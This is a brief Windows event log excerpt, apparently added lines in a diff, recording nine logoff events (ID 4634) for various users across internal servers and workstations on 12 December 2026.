+2026-12-12T07:01:28Z WinEventLog host=FILE-SRV-01 HostIp=10.10.0.21 EventID=4634 LogonType=11 TargetUser=n.lysenko
+2026-12-12T07:02:28Z WinEventLog host=SQL-02 HostIp=10.10.0.31 EventID=4634 LogonType=3 TargetUser=l.ivanova
+2026-12-12T07:03:11Z WinEventLog host=WS-MKT-09 HostIp=10.10.2.29 EventID=4634 LogonType=3 TargetUser=o.hrytsenko
+2026-12-12T07:11:42Z WinEventLog host=SQL-02 HostIp=10.10.0.31 EventID=4634 LogonType=11 TargetUser=s.moroz
+2026-12-12T07:24:58Z WinEventLog host=WS-HR-12 HostIp=10.10.2.61 EventID=4634 LogonType=2 TargetUser=o.hrytsenko
+2026-12-12T07:31:42Z WinEventLog host=WS-DEV-02 HostIp=10.10.2.52 EventID=4634 LogonType=3 TargetUser=s.moroz
+2026-12-12T07:37:29Z WinEventLog host=WS-HR-12 HostIp=10.10.2.61 EventID=4634 LogonType=11 TargetUser=k.savchuk
+2026-12-12T07:42:05Z WinEventLog host=FILE-SRV-01 HostIp=10.10.0.21 EventID=4634 LogonType=2 TargetUser=v.tkachenko
+2026-12-12T07:56:16Z WinEventLog host=WS-HR-12 HostIp=10.10.2.61 EventID=4634 LogonType=3 TargetUser=l.ivanova
